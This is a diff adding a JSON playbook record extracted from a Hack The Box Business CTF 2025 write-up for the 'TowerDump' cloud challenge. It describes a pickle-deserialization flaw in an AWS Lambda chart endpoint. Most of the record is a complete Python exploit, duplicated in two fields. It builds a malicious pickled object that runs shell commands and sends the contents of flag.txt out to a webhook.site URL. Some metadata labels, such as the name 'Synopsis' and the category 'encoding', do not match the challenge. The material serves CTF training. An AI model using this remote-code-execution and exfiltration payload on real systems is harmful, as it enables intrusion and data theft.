@@ -1,0 +1,137 @@
+{
+  "id": "hackthebox-business-ctf-2025-030908c7e329",
+  "technique_id": "TECH-CA9610DA838FE502",
+  "name": "Synopsis",
+  "category": "misc",
+  "schema_category": "miscellaneous",
+  "subcategory": "encoding",
+  "platform": "Business CTF 2025",
+  "difficulty": "",
+  "os": "",
+  "services": [
+    "http",
+    "https"
+  ],
+  "technologies": [
+    "Python",
+    "AWS",
+    "Git"
+  ],
+  "description": "TowerDump 13th May 2025 Prepared By: endoffile Challenge Author: endoffile Difficulty: Easy Classification: Official",
+  "concept": "In ./src/dashboard/app.py, we identified an /api/chart API endpoint that functions as a proxy to an AWS Lambda function. Further inspection of the Lambda function revealed that it accepts chart data in Python's pickle format. This is particularly concerning because Python's pickle module is known for its security vulnerabilities during deserialization. When the data source is compromised, pickle can be exploited to execute arbitrary code during the deserialization process.",
+  "objective": "Reproduce the documented solution for Synopsis and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Basic AWS Lambda knowledge",
+    "Python code injection techniques",
+    "Basic web application testing",
+    "Understanding of serverless security"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "not stated"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "hackthebox/business-ctf-2025",
+    "url": "https://github.com/hackthebox/business-ctf-2025/blob/2fe100549cd0f344d2fd4bb055fb4df0679aecec/cloud/TowerDump/README.md",
+    "author": "hackthebox",
+    "license": "not stated",
+    "path": "cloud/TowerDump/README.md",
+    "commit": "2fe100549cd0f344d2fd4bb055fb4df0679aecec",
+    "retrieved_at": "2026-11-27T10:05:54.882596+00:00",
+    "content_sha256": "f2be5181707567ead7de0a19523a470302f08629de98632eb7e08710a520b18a",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "c6045ec3178770bc1ed669ceeeb94bc6d459508ccf072e74bc828986e2fb3129",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 1,
+      "failed": 0,
+      "skipped": 0,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "format": "markdown",
+    "source_urls": [
+      "https://github.com/hackthebox/business-ctf-2025/blob/2fe100549cd0f344d2fd4bb055fb4df0679aecec/cloud/TowerDump/README.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/hackthebox/business-ctf-2025/blob/2fe100549cd0f344d2fd4bb055fb4df0679aecec/cloud/TowerDump/README.md"
+  ],
+  "source_repository": "hackthebox/business-ctf-2025",
+  "author": "hackthebox",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 1/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-27T10:05:54.882632+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "Synopsis",
+      "encoding",
+      "Business CTF 2025"
+    ],
+    "services": [
+      "http",
+      "https"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "full-exploit",
+      "phase": "exploitation",
+      "title": "Full Exploit",
+      "action": "The exploit code leverages Python's pickle deserialization vulnerability to achieve remote code execution on the Lambda function. Here's a breakdown of how it works: The code uses Python's pickle module to create a malicious serialized payload that will execute arbitrary commands when deserialized A webhook URL is defined to receive the exfiltrated flag data The exploit consists of several key components: A malicious Python class PickleRCE that executes shell commands when deserialized Functions",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "import pickle\nimport base64\nimport urllib.request\nimport json\nfrom datetime import datetime, timedelta\n\n# AWS Credentials obtained from git repository\nWEBHOOK_URL = \"https://webhook.site/d1709498-fd25-47e0-a84b-feb12f4664aa\"\n\nbase_url = \"http://localhost\"\n\n# Malicious Python code to be executed on target\n# This code reads the flag file and sends its content to our webhook\nrce_code = '''\nimport json,urllib.request,subprocess;\ndata=subprocess.check_output([\"cat\", \"flag.txt\"]).decode();\nurllib.request.urlopen(\"WEBHOOK_URL\",data=data.encode(\"utf-8\"));\n'''.replace(\"\\n\", \"\").replace(\"WEBHOOK_URL\", WEBHOOK_URL)\n\n# Pickle exploitation class\nclass PickleRCE(object):\n    def __reduce__(self):\n        import os\n        return (os.system,(f\"python3 -c '{rce_code}'\",))\n\ndef create_payload():\n    \"\"\"\n    Create and encode the pickled payload\n    \"\"\"\n    try:\n        # Create the pickled object\n        pickled_obj = pickle.dumps(PickleRCE())\n        # Encode to base64\n        encoded_payload = base64.b64encode(pickled_obj).decode('utf-8')\n        return encoded_payload\n    except Exception as e:\n        print(f\"[-] Error creating payload: {str(e)}\")\n        return None\n\ndef send_pickled_payload():\n    \"\"\"\n    Send the pickled payload to the Lambda function in JSON format\n    \"\"\"\n    try:\n        # Create the payload\n        payload = create_payload()\n        if not payload:\n            return\n\n        # Prepare the request\n        url = f\"{base_url}/api/chart\"\n        headers = {\n            'Content-Type': 'application/json',\n            'X-Pickled': 'true'\n        }\n\n        # Create JSON payload with pickled data\n        json_payload = {\n            \"data\": payload,\n            \"pickled\": True,\n            \"labels\": [\"00:00\", \"01:00\"],\n            \"values\": [1.0, 2.0]\n        }\n\n        # Convert JSON payload to bytes\n        payload_bytes = json.dumps(json_payload).encode('utf-8')\n\n        print(\"[+] Sending pickled payload to Lambda function...\")\n        print(f\"[+] Target URL: {url}\")\n        print(f\"[+] Headers: {headers}\")\n        print(f\"[+] Payload length: {len(payload_bytes)} bytes\")\n\n        # Create and send the request\n        req = urllib.request.Request(\n            url=url,\n            data=payload_bytes,\n            headers=headers,\n            method='POST'\n        )\n\n        try:\n            # Send request and get response\n            response = urllib.request.urlopen(req)\n            print(f\"[+] Response Status: {response.status}\")\n            response_data = response.read().decode('utf-8')\n            print(f\"[+] Response: {response_data}\")\n        except urllib.error.HTTPError as e:\n            if e.code == 500:\n                print(\"[+] Received status code 500 - This might indicate successful RCE!\")\n                print(\"[+] Check your webhook for the flag...\")\n\n    except Exception as e:\n        print(f\"[-] Error sending payload: {str(e)}\")\n\ndef main():\n    print(\"[*] Starting Lambda RCE Exploit\")\n    print(f\"[*] Target URL: {base_url}/prod/chart\")\n    print(f\"[*] Webhook URL: {WEBHOOK_URL}\")\n    print(\"[*] Generated pickled payload\")\n\n    # Send the payload\n    send_pickled_payload()\nif __name__ == \"__main__\":\n    main()",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "full-exploit",
+      "phase": "exploitation",
+      "title": "Full Exploit",
+      "action": "The exploit code leverages Python's pickle deserialization vulnerability to achieve remote code execution on the Lambda function. Here's a breakdown of how it works: The code uses Python's pickle module to create a malicious serialized payload that will execute arbitrary commands when deserialized A webhook URL is defined to receive the exfiltrated flag data The exploit consists of several key components: A malicious Python class PickleRCE that executes shell commands when deserialized Functions",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "import pickle\nimport base64\nimport urllib.request\nimport json\nfrom datetime import datetime, timedelta\n\n# AWS Credentials obtained from git repository\nWEBHOOK_URL = \"https://webhook.site/d1709498-fd25-47e0-a84b-feb12f4664aa\"\n\nbase_url = \"http://localhost\"\n\n# Malicious Python code to be executed on target\n# This code reads the flag file and sends its content to our webhook\nrce_code = '''\nimport json,urllib.request,subprocess;\ndata=subprocess.check_output([\"cat\", \"flag.txt\"]).decode();\nurllib.request.urlopen(\"WEBHOOK_URL\",data=data.encode(\"utf-8\"));\n'''.replace(\"\\n\", \"\").replace(\"WEBHOOK_URL\", WEBHOOK_URL)\n\n# Pickle exploitation class\nclass PickleRCE(object):\n    def __reduce__(self):\n        import os\n        return (os.system,(f\"python3 -c '{rce_code}'\",))\n\ndef create_payload():\n    \"\"\"\n    Create and encode the pickled payload\n    \"\"\"\n    try:\n        # Create the pickled object\n        pickled_obj = pickle.dumps(PickleRCE())\n        # Encode to base64\n        encoded_payload = base64.b64encode(pickled_obj).decode('utf-8')\n        return encoded_payload\n    except Exception as e:\n        print(f\"[-] Error creating payload: {str(e)}\")\n        return None\n\ndef send_pickled_payload():\n    \"\"\"\n    Send the pickled payload to the Lambda function in JSON format\n    \"\"\"\n    try:\n        # Create the payload\n        payload = create_payload()\n        if not payload:\n            return\n\n        # Prepare the request\n        url = f\"{base_url}/api/chart\"\n        headers = {\n            'Content-Type': 'application/json',\n            'X-Pickled': 'true'\n        }\n\n        # Create JSON payload with pickled data\n        json_payload = {\n            \"data\": payload,\n            \"pickled\": True,\n            \"labels\": [\"00:00\", \"01:00\"],\n            \"values\": [1.0, 2.0]\n        }\n\n        # Convert JSON payload to bytes\n        payload_bytes = json.dumps(json_payload).encode('utf-8')\n\n        print(\"[+] Sending pickled payload to Lambda function...\")\n        print(f\"[+] Target URL: {url}\")\n        print(f\"[+] Headers: {headers}\")\n        print(f\"[+] Payload length: {len(payload_bytes)} bytes\")\n\n        # Create and send the request\n        req = urllib.request.Request(\n            url=url,\n            data=payload_bytes,\n            headers=headers,\n            method='POST'\n        )\n\n        try:\n            # Send request and get response\n            response = urllib.request.urlopen(req)\n            print(f\"[+] Response Status: {response.status}\")\n            response_data = response.read().decode('utf-8')\n            print(f\"[+] Response: {response_data}\")\n        except urllib.error.HTTPError as e:\n            if e.code == 500:\n                print(\"[+] Received status code 500 - This might indicate successful RCE!\")\n                print(\"[+] Check your webhook for the flag...\")\n\n    except Exception as e:\n        print(f\"[-] Error sending payload: {str(e)}\")\n\ndef main():\n    print(\"[*] Starting Lambda RCE Exploit\")\n    print(f\"[*] Target URL: {base_url}/prod/chart\")\n    print(f\"[*] Webhook URL: {WEBHOOK_URL}\")\n    print(\"[*] Generated pickled payload\")\n\n    # Send the payload\n    send_pickled_payload()\nif __name__ == \"__main__\":\n    main()",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "gobuster",
+    "python",
+    "file",
+    "git"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-27T10:05:55.751712+00:00",
+  "updated_at": "2026-11-27T10:05:55.751726+00:00"
+}
